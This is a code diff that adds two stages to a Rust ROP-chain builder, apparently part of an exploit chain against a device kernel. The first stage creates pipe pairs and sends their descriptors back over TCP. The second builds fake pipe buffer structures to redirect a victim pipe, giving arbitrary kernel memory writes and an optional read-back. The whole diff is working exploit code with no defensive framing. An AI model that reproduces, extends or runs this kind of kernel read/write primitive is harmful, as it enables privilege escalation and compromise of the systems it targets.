@@ -1663,4 +1663,155 @@ impl RelapseStages {
         );
         r.build(false)
     }
+
+    /// Create two pipe pairs via pipe2() and send back the 4 fds (16 bytes).
+    pub fn stage_pipe2_x2(&self) -> Vec<u8> {
+        info!("Stage: pipe2_x2");
+        let mut r = self.new_rop();
+        self.diag_marker(&mut r, b"S:PIPE2X");
+        let pipe_buf = self.scratch + 0x1D00;
+
+        // pipe2(&pipe_buf[0], 0) — master pair
+        r.align();
+        r.pop_rdi(pipe_buf);
+        r.pop_rsi(0);
+        r.call_lk(self.fw.lk.pipe2);
+
+        // pipe2(&pipe_buf[8], 0) — victim pair
+        r.align();
+        r.pop_rdi(pipe_buf + 8);
+        r.pop_rsi(0);
+        r.call_lk(self.fw.lk.pipe2);
+
+        // Send 16 bytes: [master_rd, master_wr, victim_rd, victim_wr]
+        let bs = r.tcp_send(16);
+        r.set(bs, pipe_buf);
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
+        r.build(false)
+    }
+
+    /// Write kernel values via crossed pipe R/W, optionally verify.
+    ///
+    /// For each (addr, val): builds a pipebuf struct pointing at addr,
+    /// flushes it through the master pipe to redirect the victim pipe's
+    /// buffer, then writes the value through the victim pipe.
+    ///
+    /// pipe_fds: [master_rd, master_wr, victim_rd, victim_wr]
+    /// If verify_addr != 0, reads 8 bytes from it after all writes
+    /// and sends back (8B). Otherwise sends 4B zero ack.
+    pub fn stage_pipe_kw32_batch(
+        &self,
+        writes: &[(u64, u32)],
+        pipe_fds: [i32; 4],
+        verify_addr: u64,
+    ) -> Vec<u8> {
+        info!(count = writes.len(), "Stage: pipe_kw32_batch");
+        let mut r = self.new_rop();
+        self.diag_marker(&mut r, b"S:PKW32B");
+        let pipebuf = self.scratch + 0x1A00; // 24 bytes for pipebuf struct
+        let valslot = self.scratch + 0x1A18; // 4-8 bytes for the write/read value
+
+        let mrd = pipe_fds[0] as u64;
+        let mwr = pipe_fds[1] as u64;
+        let _vrd = pipe_fds[2] as u64;
+        let vwr = pipe_fds[3] as u64;
+
+        for &(addr, val) in writes {
+            // Build pipebuf: {cnt=4, in=0, out=0, size=0x4000, buffer=addr}
+            r.pop_rax(4);
+            r.pop_rdi(pipebuf);
+            r.store(); // cnt = 4
+            r.pop_rax(0);
+            r.pop_rdi(pipebuf + 4);
+            r.store(); // in = 0
+            r.pop_rdi(pipebuf + 8);
+            r.store(); // out = 0
+            r.pop_rax(0x4000);
+            r.pop_rdi(pipebuf + 12);
+            r.store(); // size = 0x4000
+            r.pop_rax(addr & 0xFFFFFFFF);
+            r.pop_rdi(pipebuf + 16);
+            r.store(); // buffer lo
+            r.pop_rax((addr >> 32) & 0xFFFFFFFF);
+            r.pop_rdi(pipebuf + 20);
+            r.store(); // buffer hi
+
+            // flush: write(master_wr, pipebuf, 24)
+            r.align();
+            r.set_args(mwr, pipebuf, 24, None);
+            r.call_lk(self.fw.lk.write);
+
+            // flush: read(master_rd, pipebuf, 24)
+            r.align();
+            r.set_args(mrd, pipebuf, 24, None);
+            r.call_lk(self.fw.lk.read);
+
+            // Store value, write(victim_wr, &value, 4)
+            r.pop_rax(val as u64);
+            r.pop_rdi(valslot);
+            r.store();
+            r.align();
+            r.set_args(vwr, valslot, 4, None);
+            r.call_lk(self.fw.lk.write);
+        }
+
+        if verify_addr != 0 {
+            let vrd = pipe_fds[2] as u64;
+
+            // Build pipebuf for 8-byte read from verify_addr
+            r.pop_rax(8);
+            r.pop_rdi(pipebuf);
+            r.store();
+            r.pop_rax(0);
+            r.pop_rdi(pipebuf + 4);
+            r.store();
+            r.pop_rdi(pipebuf + 8);
+            r.store();
+            r.pop_rax(0x4000);
+            r.pop_rdi(pipebuf + 12);
+            r.store();
+            r.pop_rax(verify_addr & 0xFFFFFFFF);
+            r.pop_rdi(pipebuf + 16);
+            r.store();
+            r.pop_rax((verify_addr >> 32) & 0xFFFFFFFF);
+            r.pop_rdi(pipebuf + 20);
+            r.store();
+
+            // flush
+            r.align();
+            r.set_args(mwr, pipebuf, 24, None);
+            r.call_lk(self.fw.lk.write);
+            r.align();
+            r.set_args(mrd, pipebuf, 24, None);
+            r.call_lk(self.fw.lk.read);
+
+            // read 8 bytes from victim_rd
+            r.align();
+            r.set_args(vrd, valslot, 8, None);
+            r.call_lk(self.fw.lk.read);
+
+            let buf_slot = r.tcp_send(8);
+            r.set(buf_slot, valslot);
+        } else {
+            // Send 4-byte zero ack
+            r.pop_rax(0);
+            r.pop_rdi(valslot);
+            r.store();
+            let buf_slot = r.tcp_send(4);
+            r.set(buf_slot, valslot);
+        }
+
+        r.reload_loop(
+            self.reload_dest(),
+            self.reload_size,
+            Some(self.conn_fd_loc),
+            None,
+        );
+        r.build(false)
+    }
 }
